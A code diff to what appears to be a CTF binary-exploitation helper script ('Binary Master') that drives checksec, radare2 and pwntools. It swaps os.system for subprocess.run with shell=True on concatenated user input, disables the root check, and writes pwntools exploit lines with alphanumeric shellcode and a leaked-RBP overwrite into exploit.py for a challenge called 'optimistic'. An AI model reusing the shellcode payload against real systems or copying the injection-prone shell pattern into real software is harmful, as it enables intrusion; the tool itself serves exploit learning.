@@ -1,4 +1,3 @@
-# BINARY MASTER
 #!/usr/bin/python3
 # coding:UTF-8
 
@@ -17,6 +16,7 @@
 
 import os
 import sys
+import subprocess
 import r2pipe
 import sqlite3
 import pyfiglet
@@ -24,6 +24,9 @@ import linecache
 import webbrowser
 
 from termcolor import colored
+
+env = os.environ.copy()
+env["PYTHONWARNINGS"] = "ignore::SyntaxWarning"
 
 # -------------------------------------------------------------------------------------
 # AUTHOR  : Terence Broadbent                                                    
@@ -81,10 +84,10 @@ def spacePadding(variable,value):
    return variable  
      
 def command(variable):
-   if bugHunt == 1:
-      print(colored(variable, colour5))
-   os.system(variable)
-   return 
+    if bugHunt == 1:
+        print(colored(variable, colour5))
+    subprocess.run(variable, shell=True, env=env)
+    return
  
 def prompt():
    null = input("\nPress ENTER to continue...")
@@ -520,11 +523,11 @@ def options():
 # Modified: N/A                                                               
 # -------------------------------------------------------------------------------------
 
-if os.geteuid() != 0:
-   print("\n[*] Please run this python3 script as root...")
-   exit(1)
-else:
-   bugHunt = 0  
+#if os.geteuid() != 0:
+#   print("\n[*] Please run this python3 script as root...")
+#   exit(1)
+#else:
+bugHunt = 0
     
 # -------------------------------------------------------------------------------------
 # AUTHOR  : Terence Broadbent                                                    
@@ -537,10 +540,10 @@ else:
 localDir = "BINARY-MASTER"
 flavour = "intel"
 
-colour0 = "red"
+colour3 = "red"
 colour1 = "grey"
 colour2 = "cyan"
-colour3 = "blue"
+colour0 = "blue"
 colour4 = "black"
 colour5 = "white"
 colour6 = "green"
@@ -1596,10 +1599,10 @@ while True:
          print("[-] Filename not specified...")
       else:
          print(colored("[*] Examining filename " + localDir + "/" + DATA[0].rstrip(" ") + "...\n", colour3))
-         command("checksec --file=" + localDir + "/" + DATA[0].rstrip(" ") + " 2> checksec.tmp")
+         command("checksec --file=" + localDir + "/" + DATA[0].rstrip(" ") + " | tee checksec.tmp")
          cutLine("*", "checksec.tmp")
          parsFile("checksec.tmp")
-         catsFile("checksec.tmp")
+#         catsFile("checksec.tmp")
          print()
          print("If RELRO is set to full, then the entire GOT is read-only which removes the ability to perform a 'GOT overwrite' attack...")
          print("If CANARY is found, then the program checks to see if the stack has been smashed...")
@@ -2379,7 +2382,7 @@ while True:
             
          if DATA[0][:10] == "optimistic":
             command("echo 's.sendlineafter(\":\", \"y\")' >> " + localDir + "/exploit.py")
-            command("echo 'rbp_addr = int(re.search(r\"(0x[\w\d]+)\", s.recvlineS()).group(0), 16)' >> " + localDir + "/exploit.py")
+            command("echo 'rbp_addr = int(re.search(r\"(0x[\\w\\d]+)\", s.recvlineS()).group(0), 16)' >> " + localDir + "/exploit.py")
             command("echo 'rbp_addr -= 96 # point at RSP instead of RBP' >> " + localDir + "/exploit.py")
             command("echo 'shellcode = \"XXj0TYX45Pk13VX40473At1At1qu1qv1qwHcyt14yH34yhj5XVX1FK1FSH3FOPTj0X40PP4u4NZ4jWSEW18EF0V\"' >> " + localDir + "/exploit.py")
             command("echo 'payload = flat([shellcode, cyclic(offset - len(shellcode)), rbp_addr])' >> " + localDir + "/exploit.py")
